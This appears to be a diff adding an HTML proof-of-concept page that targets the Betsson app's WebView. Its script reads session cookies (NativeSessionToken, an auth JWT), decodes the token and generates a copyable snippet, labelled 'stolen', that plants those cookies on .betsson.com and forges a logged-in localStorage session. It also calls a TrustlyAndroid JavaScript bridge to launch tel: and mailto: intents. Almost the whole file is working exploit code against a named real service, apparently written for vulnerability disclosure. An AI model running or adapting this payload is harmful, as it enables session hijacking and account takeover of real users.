@@ -1,0 +1,197 @@
+<!doctype html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Betsson Cookie PoC (HTTPS host)</title>
+<style>
+  html, body { margin:0; padding:0; background:#f6f8fb; color:#111; font-family:sans-serif; }
+  body { padding:8px; }
+  .panel { background:#fff; border:1px solid #ccc; border-radius:8px; padding:10px; margin-bottom:10px; }
+  h2 { font-size:15px; margin:0 0 8px; color:#111; }
+  .hint { font-size:12px; color:#555; margin:8px 0 4px; font-weight:700; }
+  pre { margin:0; padding:8px; background:#f0f2f5; border:1px solid #ddd; border-radius:6px; font-size:11px; white-space:pre-wrap; word-break:break-all; color:#111; }
+  button { display:block; width:100%; padding:12px; font-size:15px; font-weight:700; color:#fff; background:#1f5fa8; border:0; border-radius:8px; margin-top:8px; }
+  button.tel { background:#1f7a3a; }
+  button.mail { background:#7a3f1f; }
+  .status { display:block; min-height:16px; margin-top:6px; font-size:12px; color:#0a6b2d; word-break:break-all; }
+</style>
+</head>
+<body>
+<div class="panel">
+  <h2>1) Full headers on opened site</h2>
+  <div class="hint">Cookie header (document.cookie, full values):</div>
+  <pre id="cookieHeader">Reading WebView cookies...</pre>
+  <div class="hint">Parsed cookies:</div>
+  <pre id="cookieValues">Reading...</pre>
+  <div class="hint">Note: server-side request headers such as Auth/X-OBG are not exposed by JavaScript on a static page.</div>
+</div>
+
+<div class="panel">
+  <h2>2) Impact controls</h2>
+  <button id="copyBtn" onclick="copyConsole()">Click to copy JS console</button>
+  <span id="copyStatus" class="status">Reading WebView cookies...</span>
+  <button class="tel" onclick="openIntent('tel:10012345678')">Start tel: URI</button>
+  <button class="mail" onclick="openIntent('mailto:poc@example.com?subject=Betsson%20PoC&body=tel-mailto-poc')">Start mailto URI</button>
+  <span id="intentStatus" class="status"></span>
+</div>
+
+<script>
+var statusEl = document.getElementById('copyStatus');
+var headerEl = document.getElementById('cookieHeader');
+var valuesEl = document.getElementById('cookieValues');
+var intentStatusEl = document.getElementById('intentStatus');
+var liveCode = '';
+
+function parseDocumentCookies() {
+  var out = { NativeSessionToken: '', auth: '', native_groupIB_session: '' };
+  var parts = (document.cookie || '').split('; ');
+  for (var i = 0; i < parts.length; i++) {
+    var p = parts[i];
+    var eq = p.indexOf('=');
+    if (eq < 0) continue;
+    var name = p.slice(0, eq).trim();
+    var value = p.slice(eq + 1);
+    if (name === 'NativeSessionToken') out.NativeSessionToken = value;
+    else if (name === 'auth') out.auth = value;
+    else if (name === 'native_groupIB_session' || name === 'native_groupib_session') out.native_groupIB_session = value;
+  }
+  return out;
+}
+
+function updateHeaderDisplay(c) {
+  headerEl.textContent = 'Cookie: ' + (document.cookie || '(empty)');
+  valuesEl.textContent =
+    'NativeSessionToken = ' + (c.NativeSessionToken || '(missing)') + '\n' +
+    'auth = ' + (c.auth || '(missing)') + '\n' +
+    'native_groupIB_session = ' + (c.native_groupIB_session || '(optional/absent)');
+}
+
+function decodeJwtPayload(token) {
+  try {
+    var parts = token.split('.');
+    if (parts.length !== 3) return null;
+    var seg = parts[1].replace(/-/g, '+').replace(/_/g, '/');
+    while (seg.length % 4) seg += '=';
+    return JSON.parse(atob(seg));
+  } catch (e) {
+    return null;
+  }
+}
+
+function buildCode(c) {
+  var stolen = {
+    NativeSessionToken: c.NativeSessionToken,
+    auth: c.auth
+  };
+  if (c.native_groupIB_session) stolen.native_groupIB_session = c.native_groupIB_session;
+  return '(function () {\n' +
+    '  var stolen = ' + JSON.stringify(stolen) + ';\n' +
+    '  Object.keys(stolen).forEach(function (name) {\n' +
+    '    document.cookie = name + \'=\' + stolen[name] + \'; path=/; domain=.betsson.com; secure\';\n' +
+    '  });\n' +
+    '  try {\n' +
+    '    var p = JSON.parse(atob(stolen.auth.split(\'.\')[1].replace(/-/g, \'+\').replace(/_/g, \'/\')));\n' +
+    '    var session = {\n' +
+    '      timeToLiveSeconds: 36000,\n' +
+    '      customerId: p.userId,\n' +
+    '      jurisdiction: String(p.jurisdiction || \'\').toUpperCase(),\n' +
+    '      isFirstLogin: false,\n' +
+    '      token: stolen.auth,\n' +
+    '      startReason: \'Login\',\n' +
+    '      startTimestamp: Date.now()\n' +
+    '    };\n' +
+    '    localStorage.setItem(\'session\', JSON.stringify(session));\n' +
+    '    localStorage.setItem(\'session-token-expiration\', String(Date.now() + 36000 * 1000));\n' +
+    '    window.dispatchEvent(new StorageEvent(\'storage\', {\n' +
+    '      key: \'session\',\n' +
+    '      newValue: JSON.stringify(session),\n' +
+    '      storageArea: localStorage,\n' +
+    '      url: location.href\n' +
+    '    }));\n' +
+    '    console.log(\'Betsson session restored\', p.userId);\n' +
+    '  } catch (e) {\n' +
+    '    console.error(\'session bootstrap failed\', e);\n' +
+    '  }\n' +
+    '})();';
+}
+
+function readCookies() {
+  var c = parseDocumentCookies();
+  updateHeaderDisplay(c);
+  if (!c.NativeSessionToken || !c.auth) {
+    liveCode = '';
+    statusEl.textContent = 'Missing cookies: NativeSessionToken=' + (!!c.NativeSessionToken) +
+      ' auth=' + (!!c.auth) + ' groupIB=' + (!!c.native_groupIB_session);
+    return false;
+  }
+  var p = decodeJwtPayload(c.auth);
+  if (!p || !p.userId) {
+    liveCode = '';
+    statusEl.textContent = 'Invalid auth cookie format';
+    return false;
+  }
+  liveCode = buildCode(c);
+  statusEl.textContent = 'Ready to copy JS console with live cookies';
+  return true;
+}
+
+function copyConsole() {
+  if (!liveCode && !readCookies()) return;
+  var code = liveCode;
+  function ok() { statusEl.textContent = 'Copied JS console with live cookies'; }
+  function fail(e) { statusEl.textContent = 'Copy failed: ' + e; }
+  if (navigator.clipboard && navigator.clipboard.writeText) {
+    navigator.clipboard.writeText(code).then(ok, function () { legacyCopy(code, ok, fail); });
+  } else {
+    legacyCopy(code, ok, fail);
+  }
+}
+
+function legacyCopy(code, ok, fail) {
+  try {
+    var ta = document.createElement('textarea');
+    ta.value = code;
+    ta.style.position = 'fixed';
+    ta.style.left = '-9999px';
+    ta.style.top = '0';
+    document.body.appendChild(ta);
+    ta.focus();
+    ta.select();
+    var done = document.execCommand('copy');
+    document.body.removeChild(ta);
+    if (done) ok(); else fail('execCommand returned false');
+  } catch (e) {
+    fail(e);
+  }
+}
+
+function openIntent(uri) {
+  intentStatusEl.textContent = 'Opening ' + uri;
+  try {
+    if (window.TrustlyAndroid && typeof window.TrustlyAndroid.onTrustlyCheckoutRedirect === 'function') {
+      window.TrustlyAndroid.onTrustlyCheckoutRedirect(JSON.stringify({ url: uri }));
+      intentStatusEl.textContent = 'Sent via TrustlyAndroid: ' + uri;
+      return;
+    }
+  } catch (e) {
+    intentStatusEl.textContent = 'TrustlyAndroid error: ' + e;
+  }
+  try {
+    window.location.href = uri;
+    intentStatusEl.textContent = 'Navigating: ' + uri;
+  } catch (e2) {
+    intentStatusEl.textContent = 'Failed: ' + e2;
+  }
+}
+
+var tries = 0;
+function pollCookies() {
+  if (readCookies()) return;
+  tries++;
+  if (tries < 20) setTimeout(pollCookies, 250);
+}
+pollCookies();
+</script>
+</body>
+</html>
